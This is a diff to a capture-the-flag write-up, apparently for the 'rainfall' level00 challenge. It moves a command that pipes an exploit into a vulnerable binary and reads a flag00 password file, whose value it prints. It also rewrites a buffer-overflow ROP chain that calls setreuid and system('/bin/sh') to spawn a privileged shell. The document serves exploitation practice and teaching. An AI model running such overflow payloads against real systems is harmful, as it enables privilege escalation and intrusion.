@@ -131,12 +131,17 @@ payload =  filler + retaddr + sled + sc + b"\n"
 sys.stdout.buffer.write(payload)
 ```
 
+```shell
+(python3 prog.py; cat) | ./case
+...
+cat /home/flag00/.pass
+czugaihitjx0lys47blkh0qwtzz1c9g6
+```
+
 Simpler method with ROP chain that we used from level03 and above:
 
-```shell
-level00@rainfall:~$ python3 -c '
-import sys, struct
-p64 = lambda x: struct.pack("<Q", x)
+```python
+from pwn import *
 
 payload  = b"A" * 88
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
@@ -147,14 +152,6 @@ payload += p64(0x7ffff7d27370)   # setreuid
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
 payload += p64(0x7ffff7dcc42f)   # "/bin/sh"
 payload += p64(0x7ffff7c58750)   # system
-sys.stdout.buffer.write(payload)' > /tmp/test
 
-(cat /tmp/test ; cat) | ./case
-```
-
-```shell
-(python3 prog.py; cat) | ./case
-...
-cat /home/flag00/.pass
-czugaihitjx0lys47blkh0qwtzz1c9g6
+sys.stdout.buffer.write(payload)
 ```
